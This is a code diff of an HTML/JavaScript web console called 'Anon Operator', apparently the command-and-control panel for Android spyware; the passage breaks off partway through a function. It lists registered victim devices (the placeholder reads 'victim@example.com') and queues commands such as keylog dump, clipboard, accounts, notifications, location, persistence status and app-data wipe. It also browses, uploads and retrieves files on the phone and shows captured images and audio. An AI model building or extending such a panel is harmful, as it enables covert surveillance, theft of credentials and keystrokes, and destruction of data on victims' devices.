@@ -1,490 +1,613 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="utf-8"/>
-<meta name="viewport" content="width=device-width,initial-scale=1"/>
-<title>ANON Operator</title>
-<style>
-:root{
-  --bg:#06050a;--panel:#0e0c14;--card:#14121c;--line:#2a2438;--line2:#3a3250;
-  --txt:#f3edff;--mut:#9589a8;--acc:#a855f7;--acc2:#7c3aed;--ok:#34d399;--bad:#fb7185;
-  --warn:#fbbf24;--font:Inter,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;
-  --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
-  --radius:14px;
-}
-*{box-sizing:border-box}
-body{margin:0;font-family:var(--font);background:radial-gradient(1000px 500px at 15% -20%,#3b176855,transparent 55%),var(--bg);color:var(--txt);min-height:100vh}
-button,input,select,textarea{font:inherit;color:inherit}
-button{cursor:pointer;border:0;border-radius:10px;padding:9px 14px;background:linear-gradient(90deg,var(--acc2),var(--acc));color:#fff;font-weight:600}
-button.secondary{background:#1a1624;border:1px solid var(--line)}
-button.ghost{background:transparent;border:1px solid var(--line);color:var(--txt)}
-button.danger{background:#3f1220;border:1px solid #7f1d3a}
-button:disabled{opacity:.45;cursor:not-allowed}
-input,textarea,select{width:100%;background:#0a0910;border:1px solid var(--line);border-radius:10px;padding:10px 12px}
-input:focus,textarea:focus,select:focus{outline:1px solid #7c3aed88;border-color:#7c3aed88}
-label{display:block;font-size:11px;letter-spacing:.04em;text-transform:uppercase;color:var(--mut);margin:0 0 6px}
-.shell{max-width:1280px;margin:0 auto;padding:18px}
-.topbar{display:flex;justify-content:space-between;align-items:center;gap:12px;margin-bottom:16px}
-.brand{display:flex;align-items:center;gap:10px;font-weight:700;letter-spacing:.14em;font-size:13px}
-.mark{width:28px;height:28px;border-radius:8px;display:grid;place-items:center;background:linear-gradient(135deg,var(--acc2),var(--acc));font-size:12px}
-.muted{color:var(--mut);font-size:13px}
-.mono{font-family:var(--mono);font-size:12px}
-.grid{display:grid;gap:14px}
-@media(min-width:1000px){.grid.main{grid-template-columns:340px 1fr}}
-.card{background:linear-gradient(180deg,#161221,#100e18);border:1px solid var(--line);border-radius:var(--radius);padding:14px}
-.card h3{margin:0 0 10px;font-size:13px;letter-spacing:.06em;text-transform:uppercase;color:#d8c8ff}
-.row{display:flex;flex-wrap:wrap;gap:8px;align-items:center}
-.stack{display:grid;gap:10px}
-.tag{display:inline-flex;align-items:center;gap:6px;padding:3px 9px;border-radius:999px;font-size:11px;border:1px solid var(--line);color:var(--mut)}
-.tag.ok{color:var(--ok);border-color:#065f46;background:#064e3b33}
-.tag.off{color:var(--mut)}
-table{width:100%;border-collapse:collapse;font-size:13px}
-th,td{text-align:left;padding:9px 8px;border-bottom:1px solid var(--line);vertical-align:middle}
-th{color:var(--mut);font-size:10px;text-transform:uppercase;letter-spacing:.07em}
-tr{cursor:pointer}
-tr:hover td{background:#ffffff06}
-tr.active td{background:#a855f718}
-.cmds{display:grid;grid-template-columns:repeat(auto-fill,minmax(100px,1fr));gap:8px}
-.cmds button{background:#171225;border:1px solid var(--line);font-size:12px;padding:10px 8px}
-.cmds button:hover{border-color:var(--acc)}
-pre{background:#09080f;border:1px solid var(--line);border-radius:12px;padding:12px;overflow:auto;max-height:280px;font-size:12px;margin:0}
-#status{font-family:var(--mono);font-size:12px;color:var(--mut)}
-#gate{max-width:420px;margin:12vh auto}
-.err{color:var(--bad);font-size:13px;margin-top:8px}
-.tabs{display:flex;gap:6px;margin-bottom:12px}
-.tabs button{background:#14101c;border:1px solid var(--line)}
-.tabs button.active{border-color:var(--acc);background:#231733}
-.pathbar{display:flex;gap:8px;align-items:center}
-.pathbar input{flex:1}
-.filelist{max-height:340px;overflow:auto;border:1px solid var(--line);border-radius:12px}
-.filelist table{margin:0}
-.filelist tr td:first-child{width:36px}
-.pill{font-size:10px;padding:2px 6px;border-radius:6px;background:#1c1830;color:var(--mut)}
-.footer-note{font-size:11px;color:var(--mut);margin-top:8px}
-img.capture,audio{max-width:100%;border-radius:10px}
-.hidden{display:none !important}
-</style>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Anon Operator</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&family=Roboto+Mono:wght@400;500&display=swap" rel="stylesheet" />
+  <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Rounded:opsz,wght,FILL,GRAD@20..48,100..700,0..1,-50..200" rel="stylesheet" />
+  <script type="importmap">
+    { "imports": { "@material/web/": "https://cdn.jsdelivr.net/npm/@material/web@1.0.0/" } }
+  </script>
+  <script type="module">import "@material/web/all.js";</script>
+  <style>
+    :root {
+      color-scheme: light;
+      --md-sys-color-primary: #6750a4;
+      --md-sys-color-on-primary: #ffffff;
+      --md-sys-color-primary-container: #eaddff;
+      --md-sys-color-on-primary-container: #21005d;
+      --md-sys-color-secondary: #625b71;
+      --md-sys-color-on-secondary: #ffffff;
+      --md-sys-color-secondary-container: #e8def8;
+      --md-sys-color-on-secondary-container: #1d192b;
+      --md-sys-color-tertiary: #7d5260;
+      --md-sys-color-on-tertiary: #ffffff;
+      --md-sys-color-tertiary-container: #ffd8e4;
+      --md-sys-color-on-tertiary-container: #31111d;
+      --md-sys-color-error: #b3261e;
+      --md-sys-color-on-error: #ffffff;
+      --md-sys-color-error-container: #f9dedc;
+      --md-sys-color-on-error-container: #410e0b;
+      --md-sys-color-background: #fef7ff;
+      --md-sys-color-on-background: #1d1b20;
+      --md-sys-color-surface: #fef7ff;
+      --md-sys-color-on-surface: #1d1b20;
+      --md-sys-color-surface-variant: #e7e0ec;
+      --md-sys-color-on-surface-variant: #49454f;
+      --md-sys-color-outline: #79747e;
+      --md-sys-color-outline-variant: #cac4d0;
+      --md-sys-color-inverse-surface: #322f35;
+      --md-sys-color-inverse-on-surface: #f5eff7;
+      --md-sys-color-inverse-primary: #d0bcff;
+      --md-sys-color-surface-container-lowest: #ffffff;
+      --md-sys-color-surface-container-low: #f7f2fa;
+      --md-sys-color-surface-container: #f3edf7;
+      --md-sys-color-surface-container-high: #ece6f0;
+      --md-sys-color-surface-container-highest: #e6e0e9;
+    }
+    @media (prefers-color-scheme: dark) {
+      :root {
+        color-scheme: dark;
+        --md-sys-color-primary: #d0bcff;
+        --md-sys-color-on-primary: #381e72;
+        --md-sys-color-primary-container: #4f378b;
+        --md-sys-color-on-primary-container: #eaddff;
+        --md-sys-color-secondary: #ccc2dc;
+        --md-sys-color-on-secondary: #332d41;
+        --md-sys-color-secondary-container: #4a4458;
+        --md-sys-color-on-secondary-container: #e8def8;
+        --md-sys-color-tertiary: #efb8c8;
+        --md-sys-color-on-tertiary: #4a2439;
+        --md-sys-color-tertiary-container: #633b48;
+        --md-sys-color-on-tertiary-container: #ffd8e4;
+        --md-sys-color-error: #f2b8b5;
+        --md-sys-color-on-error: #601410;
+        --md-sys-color-error-container: #8c1d18;
+        --md-sys-color-on-error-container: #f9dedc;
+        --md-sys-color-background: #141218;
+        --md-sys-color-on-background: #e6e0e9;
+        --md-sys-color-surface: #141218;
+        --md-sys-color-on-surface: #e6e0e9;
+        --md-sys-color-surface-variant: #49454f;
+        --md-sys-color-on-surface-variant: #cac4d0;
+        --md-sys-color-outline: #938f99;
+        --md-sys-color-outline-variant: #49454f;
+        --md-sys-color-inverse-surface: #e6e0e9;
+        --md-sys-color-inverse-on-surface: #322f35;
+        --md-sys-color-inverse-primary: #6750a4;
+        --md-sys-color-surface-container-lowest: #0f0d13;
+        --md-sys-color-surface-container-low: #1d1b20;
+        --md-sys-color-surface-container: #211f26;
+        --md-sys-color-surface-container-high: #2b2930;
+        --md-sys-color-surface-container-highest: #36343b;
+      }
+    }
+    * { box-sizing: border-box; }
+    html, body { min-height: 100%; }
+    body {
+      margin: 0;
+      font-family: Roboto, system-ui, -apple-system, "Segoe UI", sans-serif;
+      background: var(--md-sys-color-background);
+      color: var(--md-sys-color-on-background);
+    }
+    .top-app-bar {
+      position: sticky;
+      top: 0;
+      z-index: 10;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      padding: 12px 24px;
+      background: var(--md-sys-color-surface-container);
+      color: var(--md-sys-color-on-surface);
+    }
+    .brand { display: flex; align-items: center; gap: 12px; min-width: 0; }
+    .brand-mark {
+      width: 40px; height: 40px; border-radius: 12px; flex: none;
+      display: grid; place-items: center;
+      background: var(--md-sys-color-primary-container);
+      color: var(--md-sys-color-on-primary-container);
+    }
+    .brand-title { font-size: 22px; line-height: 28px; font-weight: 500; letter-spacing: .02em; }
+    .status-line { font-size: 12px; line-height: 16px; color: var(--md-sys-color-on-surface-variant); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; max-width: 52vw; }
+    .actions { display: flex; align-items: center; gap: 8px; flex: none; }
+    main { max-width: 1240px; margin: 0 auto; padding: 24px; }
+    .gate-wrap { min-height: calc(100vh - 160px); display: grid; place-items: center; }
+    .gate-card { width: min(440px, 100%); padding: 28px; }
+    .gate-card h1 { font-size: 24px; line-height: 32px; font-weight: 500; margin: 16px 0 8px; }
+    .gate-card p { margin: 0 0 20px; color: var(--md-sys-color-on-surface-variant); font-size: 14px; line-height: 20px; }
+    .gate-card md-filled-button { width: 100%; margin-top: 16px; }
+    .error-text { color: var(--md-sys-color-error); font-size: 14px; line-height: 20px; min-height: 20px; margin: 12px 0 0; }
+    .layout { display: grid; gap: 24px; align-items: start; }
+    @media (min-width: 960px) { .layout { grid-template-columns: 360px minmax(0, 1fr); } }
+    .stack { display: grid; gap: 16px; min-width: 0; }
+    .card-pad { padding: 16px; }
+    .section-title { font-size: 16px; line-height: 24px; font-weight: 500; margin: 0; }
+    .supporting { color: var(--md-sys-color-on-surface-variant); font-size: 14px; line-height: 20px; margin: 4px 0 0; }
+    .row { display: flex; flex-wrap: wrap; align-items: center; gap: 8px; }
+    .grow { flex: 1; min-width: 160px; }
+    .field { width: 100%; margin-top: 12px; }
+    .field:first-child { margin-top: 0; }
+    .cmd-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(128px, 1fr)); gap: 8px; margin-top: 16px; }
+    .cmd-grid md-outlined-button { width: 100%; }
+    .tabs-panel { padding-top: 16px; }
+    .hidden { display: none !important; }
+    md-list-item.selected { --md-list-item-container-color: var(--md-sys-color-secondary-container); }
+    .device-meta { color: var(--md-sys-color-on-surface-variant); font-size: 12px; line-height: 16px; }
+    .status-pill { font-size: 12px; line-height: 16px; font-weight: 500; }
+    .status-pill.online { color: var(--md-sys-color-primary); }
+    .status-pill.offline { color: var(--md-sys-color-on-surface-variant); }
+    .path-row { display: flex; align-items: center; gap: 8px; }
+    .path-row md-outlined-text-field { flex: 1; }
+    .mono { font-family: "Roboto Mono", ui-monospace, SFMono-Regular, Menlo, monospace; }
+    pre.result {
+      margin: 0; padding: 16px; border-radius: 12px; overflow: auto; max-height: 420px;
+      background: var(--md-sys-color-surface-container-highest);
+      color: var(--md-sys-color-on-surface);
+      font-family: "Roboto Mono", ui-monospace, monospace; font-size: 12px; line-height: 18px;
+      white-space: pre-wrap; word-break: break-word;
+    }
+    .media-card { padding: 16px; margin-bottom: 12px; }
+    .media-card img, .media-card audio { max-width: 100%; border-radius: 12px; display: block; margin-top: 12px; }
+    .hint { color: var(--md-sys-color-on-surface-variant); font-size: 12px; line-height: 16px; }
+    input[type="file"] { display: none; }
+    md-linear-progress { margin-top: 16px; }
+  </style>
 </head>
 <body>
-<div class="shell">
-  <div id="gate" class="card">
-    <div class="brand"><span class="mark">A</span> ANON OPERATOR</div>
-    <p class="muted" style="margin:10px 0 14px">Sign in with your operator token to manage devices and files.</p>
-    <label>Operator token</label>
-    <input id="tokenInput" type="password" placeholder="OPERATOR_TOKEN" autocomplete="off"/>
-    <div class="row" style="margin-top:12px"><button id="unlockBtn">Continue</button></div>
-    <div class="err" id="gateErr"></div>
-  </div>
-
-  <div id="app" class="hidden">
-    <div class="topbar">
+  <header class="top-app-bar">
+    <div class="brand">
+      <div class="brand-mark"><md-icon>security</md-icon></div>
       <div>
-        <div class="brand"><span class="mark">A</span> ANON OPERATOR</div>
-        <div id="status">Ready</div>
-      </div>
-      <div class="row">
-        <button class="ghost" id="refreshBtn">Refresh devices</button>
-        <button class="secondary" id="logoutBtn">Lock</button>
+        <div class="brand-title">Anon Operator</div>
+        <div class="status-line" id="status">Ready</div>
       </div>
     </div>
+    <div class="actions" id="appActions" hidden>
+      <md-outlined-button id="refreshBtn"><md-icon slot="icon">refresh</md-icon>Refresh devices</md-outlined-button>
+      <md-text-button id="logoutBtn"><md-icon slot="icon">lock</md-icon>Lock</md-text-button>
+    </div>
+  </header>
 
-    <div class="grid main">
+  <main>
+    <section id="gate" class="gate-wrap">
+      <md-outlined-card class="gate-card">
+        <h1>Operator sign in</h1>
+        <p>Enter the operator token to continue to the device console.</p>
+        <md-outlined-text-field id="tokenInput" label="Operator token" type="password" autocomplete="off"></md-outlined-text-field>
+        <md-filled-button id="unlockBtn">Continue</md-filled-button>
+        <p class="error-text" id="gateErr" role="alert"></p>
+      </md-outlined-card>
+    </section>
+
+    <section id="app" class="layout hidden">
       <div class="stack">
-        <div class="card">
-          <div class="row" style="justify-content:space-between;margin-bottom:8px">
-            <h3 style="margin:0">Devices</h3>
-            <div class="row">
-              <button class="ghost" id="btnOnline">Online</button>
-              <button class="ghost" id="btnUsers">All</button>
-            </div>
-          </div>
-          <div style="overflow:auto;max-height:280px">
-            <table>
-              <thead><tr><th>Status</th><th>Email</th><th>Device</th><th>Seen</th></tr></thead>
-              <tbody id="deviceBody"></tbody>
-            </table>
-          </div>
-        </div>
-
-        <div class="card">
-          <h3>Target</h3>
-          <div class="stack">
-            <div>
-              <label>Device ID</label>
-              <input id="deviceId" class="mono" placeholder="Select a row or paste UUID"/>
-            </div>
-            <div>
-              <label>Email</label>
-              <input id="email" type="email" placeholder="victim@example.com"/>
-            </div>
-          </div>
-          <p class="footer-note">Commands run on the selected device. Use email if the id is unknown.</p>
-        </div>
-      </div>
-
-      <div class="stack">
-        <div class="card">
-          <div class="tabs">
-            <button class="active" data-tab="ops">Quick actions</button>
-            <button data-tab="files">Files</button>
-            <button data-tab="result">Result</button>
-          </div>
-
-          <div id="tab-ops">
-            <div class="cmds" id="cmdGrid"></div>
-            <div class="grid" style="margin-top:12px;grid-template-columns:1fr 1fr">
-              <div>
-                <label>Custom command</label>
-                <input id="customName" placeholder="info"/>
-              </div>
-              <div>
-                <label>Args JSON</label>
-                <input id="args" placeholder='{"path":"/sdcard"}'/>
-              </div>
-            </div>
-            <div class="row" style="margin-top:10px">
-              <button id="enqueueCustom">Run command</button>
-            </div>
-          </div>
-
-          <div id="tab-files" class="hidden">
-            <div class="pathbar">
-              <button class="secondary" id="fsUp" title="Parent folder">↑</button>
-              <input id="fsPath" class="mono" value="/sdcard"/>
-              <button class="secondary" id="fsGo">Open</button>
-              <button id="fsRefresh">Refresh</button>
-            </div>
-            <div class="filelist" style="margin-top:10px">
-              <table>
-                <thead><tr><th></th><th>Name</th><th>Size</th><th></th></tr></thead>
-                <tbody id="fsBody"><tr><td colspan="4" class="muted">Open a target device, then Refresh.</td></tr></tbody>
-              </table>
-            </div>
-            <div class="stack" style="margin-top:12px">
-              <div>
-                <label>Upload to current folder</label>
-                <input type="file" id="fsFile"/>
-              </div>
+        <md-outlined-card>
+          <div class="card-pad">
+            <div class="row" style="justify-content:space-between">
+              <h2 class="section-title">Devices</h2>
               <div class="row">
-                <button id="fsUploadBtn">Upload to device</button>
-                <span class="muted" id="fsHint">Start path: /sdcard</span>
+                <md-outlined-button id="btnOnline">Online</md-outlined-button>
+                <md-outlined-button id="btnUsers">All</md-outlined-button>
               </div>
             </div>
+            <md-linear-progress id="loadingBar" indeterminate class="hidden"></md-linear-progress>
+            <md-list id="deviceList" aria-label="Devices"></md-list>
           </div>
+        </md-outlined-card>
 
-          <div id="tab-result" class="hidden">
-            <div id="mediaOut" style="margin-bottom:10px"></div>
-            <pre id="out">Results appear here.</pre>
+        <md-outlined-card>
+          <div class="card-pad">
+            <h2 class="section-title">Target</h2>
+            <p class="supporting">Commands run on the selected device. Use email if the ID is unknown.</p>
+            <md-outlined-text-field id="deviceId" class="field mono" label="Device ID"></md-outlined-text-field>
+            <md-outlined-text-field id="email" class="field" label="Email" type="email"></md-outlined-text-field>
           </div>
-        </div>
+        </md-outlined-card>
       </div>
-    </div>
-  </div>
-</div>
-<script>
-const ONLINE_MS = 45000;
-const COMMANDS = [
-  {name:'info', label:'Device info'},
-  {name:'geoloc', label:'Location'},
-  {name:'clipboard', label:'Clipboard'},
-  {name:'accounts', label:'Accounts'},
-  {name:'notifications', label:'Notifications'},
-  {name:'keylog_dump', label:'Keylog'},
-  {name:'persist_status', label:'Persist'},
-  {name:'push_text', label:'Notify', args:{text:'test'}},
-  {name:'wipe_app_data', label:'Wipe data'},
-];
 
-let token = sessionStorage.getItem('op_token') || '';
-let cwd = '/sdcard';
-const $ = (id) => document.getElementById(id);
+      <md-outlined-card>
+        <md-tabs id="panelTabs" aria-label="Operator panels">
+          <md-primary-tab id="tabBtnOps">Quick actions</md-primary-tab>
+          <md-primary-tab id="tabBtnFiles">Files</md-primary-tab>
+          <md-primary-tab id="tabBtnResult">Result</md-primary-tab>
+        </md-tabs>
 
-function setStatus(s){ $('status').textContent = s; }
-function showTab(name){
-  ['ops','files','result'].forEach(t => {
-    $('tab-'+t).classList.toggle('hidden', t !== name);
-    document.querySelector(`.tabs button[data-tab="${t}"]`).classList.toggle('active', t === name);
-  });
-}
+        <div class="card-pad">
+          <section id="tab-ops" class="tabs-panel">
+            <div class="cmd-grid" id="cmdGrid"></div>
+            <div class="row" style="margin-top:20px">
+              <md-outlined-text-field id="customName" class="grow" label="Custom command"></md-outlined-text-field>
+              <md-outlined-text-field id="args" class="grow" label="Args JSON" type="textarea" rows="2"></md-outlined-text-field>
+            </div>
+            <div class="row" style="margin-top:16px">
+              <md-filled-button id="enqueueCustom">Run command</md-filled-button>
+            </div>
+          </section>
 
-function setOut(x){
-  const pre = $('out');
-  const media = $('mediaOut');
-  media.innerHTML = '';
-  pre.textContent = typeof x === 'string' ? x : JSON.stringify(x, null, 2);
-  try { renderMedia(typeof x === 'string' ? null : x, media); } catch(e){}
-  // auto show result tab for non-file JSON dumps
-}
+          <section id="tab-files" class="tabs-panel hidden">
+            <div class="path-row">
+              <md-icon-button id="fsUp" aria-label="Parent folder"><md-icon>arrow_upward</md-icon></md-icon-button>
+              <md-outlined-text-field id="fsPath" class="mono" label="Path" value="/sdcard"></md-outlined-text-field>
+              <md-outlined-button id="fsGo">Open</md-outlined-button>
+              <md-filled-button id="fsRefresh"><md-icon slot="icon">refresh</md-icon>Refresh</md-filled-button>
+            </div>
+            <md-list id="fileList" aria-label="Files" style="margin-top:12px"></md-list>
+            <div class="row" style="margin-top:16px">
+              <input type="file" id="fsFile" />
+              <md-outlined-button id="chooseFileBtn"><md-icon slot="icon">attach_file</md-icon>Choose file</md-outlined-button>
+              <span class="hint" id="fsHint">Start path: /sdcard</span>
+              <md-filled-button id="fsUploadBtn">Upload to device</md-filled-button>
+            </div>
+          </section>
 
-function pickB64(node){
-  if (!node || typeof node !== 'object') return null;
-  const candidates = [node.data, node, node.data && node.data.data].filter(Boolean);
-  for (const c of candidates){
-    if (!c || typeof c !== 'object') continue;
-    const b64 = c.b64 || c.base64 || c.image || c.audio;
-    if (typeof b64 === 'string' && b64.length > 32){
-      return { b64, mime: c.mime || c.contentType || (b64.startsWith('/9j/')?'image/jpeg':'application/octet-stream'), name: c.name || 'download.bin' };
+          <section id="tab-result" class="tabs-panel hidden">
+            <div id="mediaOut"></div>
+            <pre class="result" id="out">Results appear here.</pre>
+          </section>
+        </div>
+      </md-outlined-card>
+    </section>
+  </main>
+
+  <script type="module">
+    const $ = (id) => document.getElementById(id);
+    const COMMANDS = [
+      { name: 'info', label: 'Device info' },
+      { name: 'geoloc', label: 'Location' },
+      { name: 'clipboard', label: 'Clipboard' },
+      { name: 'accounts', label: 'Accounts' },
+      { name: 'notifications', label: 'Notifications' },
+      { name: 'keylog_dump', label: 'Keylog' },
+      { name: 'persist_status', label: 'Persist' },
+      { name: 'push_text', label: 'Notify', args: { text: 'test' } },
+      { name: 'wipe_app_data', label: 'Wipe data' },
+    ];
+    const TAB_INDEX = { ops: 0, files: 1, result: 2 };
+    let token = '';
+    let cwd = '/sdcard';
+    let selectedDeviceId = '';
+
+    function textEl(tag, text, className) {
+      const element = document.createElement(tag);
+      if (text !== undefined) element.textContent = text;
+      if (className) element.className = className;
+      return element;
     }
-  }
-  return null;
-}
-function renderMedia(obj, mount){
-  const hit = pickB64(obj);
-  if (!hit) return;
-  const url = 'data:' + hit.mime + ';base64,' + hit.b64;
-  const card = document.createElement('div');
-  card.style.cssText = 'border:1px solid var(--line);border-radius:12px;padding:12px;background:#0a0910;margin-bottom:8px';
-  const meta = document.createElement('div');
-  meta.className = 'mono muted';
-  meta.style.marginBottom = '8px';
-  meta.textContent = (hit.name||'') + ' · ' + hit.mime + ' · ' + Math.round(hit.b64.length*0.75/1024) + ' KB';
-  card.appendChild(meta);
-  if (hit.mime.startsWith('image/')){
-    const img = document.createElement('img'); img.className='capture'; img.src=url; card.appendChild(img);
-  } else if (hit.mime.startsWith('audio/')){
-    const a = document.createElement('audio'); a.controls=true; a.src=url; card.appendChild(a);
-  }
-  const a = document.createElement('a'); a.href=url; a.download=hit.name||'file.bin'; a.textContent='Download file'; a.style.color='var(--acc)';
-  card.appendChild(document.createElement('br')); card.appendChild(a);
-  mount.appendChild(card);
-}
-
-async function api(path, opts={}){
-  const headers = Object.assign({'Content-Type':'application/json','Authorization':'Bearer '+token}, opts.headers||{});
-  const res = await fetch(path, Object.assign({}, opts, {headers}));
-  const text = await res.text();
-  let data; try{ data = JSON.parse(text);} catch{ data = {raw:text}; }
-  if (!res.ok) throw new Error((data && data.error) || (res.status+' '+text));
-  return data;
-}
-
-function ago(ts){
-  if (!ts) return '—';
-  const s = Math.max(0, Math.round((Date.now()-ts)/1000));
-  if (s < 60) return s+'s';
-  if (s < 3600) return Math.round(s/60)+'m';
-  return Math.round(s/3600)+'h';
-}
-
-function renderDevices(list){
-  const body = $('deviceBody');
-  body.innerHTML = '';
-  if (!list.length){
-    body.innerHTML = '<tr><td colspan="4" class="muted">No devices yet. Open the APK so it can register.</td></tr>';
-    return;
-  }
-  for (const d of list){
-    const tr = document.createElement('tr');
-    const model = (d.meta && (d.meta.model || d.meta.manufacturer)) || '';
-    tr.innerHTML = `<td>${d.online?'<span class="tag ok">online</span>':'<span class="tag off">offline</span>'}</td>
-      <td class="mono">${d.email||'—'}</td>
-      <td class="mono" title="${d.id}">${(d.id||'').slice(0,8)}… <span class="pill">${model}</span></td>
-      <td class="muted">${ago(d.lastSeen)}</td>`;
-    tr.onclick = () => {
-      $('deviceId').value = d.id || '';
-      $('email').value = d.email || '';
-      body.querySelectorAll('tr').forEach(x => x.classList.remove('active'));
-      tr.classList.add('active');
-      setStatus('Target ' + (d.email || d.id.slice(0,8)));
-    };
-    body.appendChild(tr);
-  }
-}
-
-async function loadUsers(){
-  setStatus('Loading devices…');
-  const list = await api('/op/devices');
-  const arr = Array.isArray(list) ? list : (list.devices || []);
-  renderDevices(arr);
-  setStatus(arr.length + ' device(s)');
-}
-async function loadOnline(){
-  setStatus('Loading online…');
-  const res = await api('/online');
-  renderDevices(res.devices || []);
-  setStatus((res.count||0) + ' online');
-}
-
-function requireTarget(){
-  const deviceId = $('deviceId').value.trim();
-  const email = $('email').value.trim();
-  if (!deviceId && !email) throw new Error('Select a device or enter an email');
-  return { deviceId, email };
-}
-
-async function enqueue(name, args){
-  const t = requireTarget();
-  let parsed = args;
-  if (parsed === undefined){
-    try { parsed = JSON.parse($('args').value || '{}'); }
-    catch { throw new Error('Args JSON invalid'); }
-  }
-  setStatus('Running ' + name + '…');
-  const body = { name, args: parsed || {} };
-  if (t.deviceId) body.deviceId = t.deviceId;
-  if (t.email) body.email = t.email;
-  const res = await api('/op/enqueue', { method:'POST', body: JSON.stringify(body) });
-  setOut(res);
-  for (let i=0;i<12;i++){
-    await new Promise(r => setTimeout(r, 2000));
-    try {
-      const result = await api('/op/result/' + res.jobId);
+    function setStatus(message) { $('status').textContent = message; }
+    function setLoading(loading) { $('loadingBar').classList.toggle('hidden', !loading); }
+    function fieldValue(id) { return String($(id).value || ''); }
+    function setField(id, value) { $(id).value = value; }
+    function showTab(name) {
+      ['ops', 'files', 'result'].forEach((tab) => {
+        $('tab-' + tab).classList.toggle('hidden', tab !== name);
+      });
+      const tabs = $('panelTabs');
+      if (tabs) tabs.activeTabIndex = TAB_INDEX[name] || 0;
+    }
+    function setOut(value) {
+      const pre = $('out');
+      const media = $('mediaOut');
+      media.replaceChildren();
+      pre.textContent = typeof value === 'string' ? value : JSON.stringify(value, null, 2);
+      try { renderMedia(typeof value === 'string' ? null : value, media); } catch (_) {}
+    }
+    function pickB64(node) {
+      if (!node || typeof node !== 'object') return null;
+      const candidates = [node.data, node, node.data && node.data.data].filter(Boolean);
+      for (const candidate of candidates) {
+        if (!candidate || typeof candidate !== 'object') continue;
+        const b64 = candidate.b64 || candidate.base64 || candidate.image || candidate.audio;
+        if (typeof b64 === 'string' && b64.length > 32) {
+          return {
+            b64,
+            mime: candidate.mime || candidate.contentType || (b64.startsWith('/9j/') ? 'image/jpeg' : 'application/octet-stream'),
+            name: candidate.name || 'download.bin',
+          };
+        }
+      }
+      return null;
+    }
+    function renderMedia(obj, mount) {
+      const hit = pickB64(obj);
+      if (!hit) return;
+      const url = 'data:' + hit.mime + ';base64,' + hit.b64;
+      const card = document.createElement('md-outlined-card');
+      card.className = 'media-card';
+      const meta = textEl('div', hit.name + ' · ' + hit.mime + ' · ' + Math.round(hit.b64.length * 0.75 / 1024) + ' KB', 'mono hint');
+      card.appendChild(meta);
+      if (hit.mime.startsWith('image/')) {
+        const img = document.createElement('img');
+        img.src = url;
+        img.alt = hit.name || 'Downloaded image';
+        card.appendChild(img);
+      } else if (hit.mime.startsWith('audio/')) {
+        const audio = document.createElement('audio');
+        audio.controls = true;
+        audio.src = url;
+        card.appendChild(audio);
+      }
+      const link = document.createElement('a');
+      link.href = url;
+      link.download = hit.name || 'file.bin';
+      link.textContent = 'Download file';
+      card.appendChild(link);
+      mount.appendChild(card);
+    }
+    async function api(path, opts = {}) {
+      const headers = Object.assign({ 'Content-Type': 'application/json', Authorization: 'Bearer ' + token }, opts.headers || {});
+      const response = await fetch(path, Object.assign({}, opts, { headers }));
+      const text = await response.text();
+      let data;
+      try { data = JSON.parse(text); } catch { data = { raw: text }; }
+      if (!response.ok) throw new Error((data && data.error) || (response.status + ' ' + text));
+      return data;
+    }
+    function ago(ts) {
+      if (!ts) return 'never';
+      const seconds = Math.max(0, Math.round((Date.now() - ts) / 1000));
+      if (seconds < 60) return seconds + 's ago';
+      if (seconds < 3600) return Math.round(seconds / 60) + 'm ago';
+      return Math.round(seconds / 3600) + 'h ago';
+    }
+    function listItem({ headline, supporting, trailingText, trailingClass, onClick }) {
+      const item = document.createElement('md-list-item');
+      item.setAttribute('type', 'button');
+      const headlineEl = textEl('div', headline, 'headline');
+      headlineEl.slot = 'headline';
+      const supportingEl = textEl('div', supporting || '', 'supporting-text');
+      supportingEl.slot = 'supporting-text';
+      item.append(headlineEl, supportingEl);
+      if (trailingText) {
+        const trailing = textEl('div', trailingText, trailingClass || '');
+        trailing.slot = 'trailing';
+        item.appendChild(trailing);
+      }
+      if (onClick) item.addEventListener('click', onClick);
+      return item;
+    }
+    function renderDevices(list) {
+      const listEl = $('deviceList');
+      listEl.replaceChildren();
+      if (!list.length) {
+        listEl.appendChild(listItem({ headline: 'No devices yet', supporting: 'Open the APK so it can register.' }));
+        return;
+      }
+      for (const device of list) {
+        const model = (device.meta && (device.meta.model || device.meta.manufacturer)) || '';
+        const item = listItem({
+          headline: device.email || device.id.slice(0, 8) + '…',
+          supporting: [model, ago(device.lastSeen)].filter(Boolean).join(' · '),
+          trailingText: device.online ? 'Online' : 'Offline',
+          trailingClass: 'status-pill ' + (device.online ? 'online' : 'offline'),
+          onClick: () => {
+            selectedDeviceId = device.id || '';
+            setField('deviceId', device.id || '');
+            setField('email', device.email || '');
+            listEl.querySelectorAll('md-list-item').forEach((row) => row.classList.remove('selected'));
+            item.classList.add('selected');
+            setStatus('Target ' + (device.email || device.id.slice(0, 8)));
+          },
+        });
+        if (device.id === selectedDeviceId) item.classList.add('selected');
+        listEl.appendChild(item);
+      }
+    }
+    async function loadUsers() {
+      setStatus('Loading devices…');
+      setLoading(true);
+      try {
+        const result = await api('/op/devices?limit=200');
+        const devices = Array.isArray(result) ? result : (result.devices || []);
+        renderDevices(devices);
+        setStatus(devices.length + ' device(s)');
+      } finally { setLoading(false); }
+    }
+    async function loadOnline() {
+      setStatus('Loading online devices…');
+      setLoading(true);
+      try {
+        const result = await api('/online?limit=200');
+        renderDevices(result.devices || []);
+        setStatus((result.total || result.count || 0) + ' online');
+      } finally { setLoading(false); }
+    }
+    function requireTarget() {
+      const deviceId = fieldValue('deviceId').trim();
+      const email = fieldValue('email').trim();
+      if (!deviceId && !email) throw new Error('Select a device or enter an email');
+      return { deviceId, email };
+    }
+    async function enqueue(name, args) {
+      const target = requireTarget();
+      let parsed = args;
+      if (parsed === undefined) {
+        try { parsed = JSON.parse(fieldValue('args') || '{}'); }
+        catch { throw new Error('Args JSON invalid'); }
+      }
+      setStatus('Running ' + name + '…');
+      setLoading(true);
+      try {
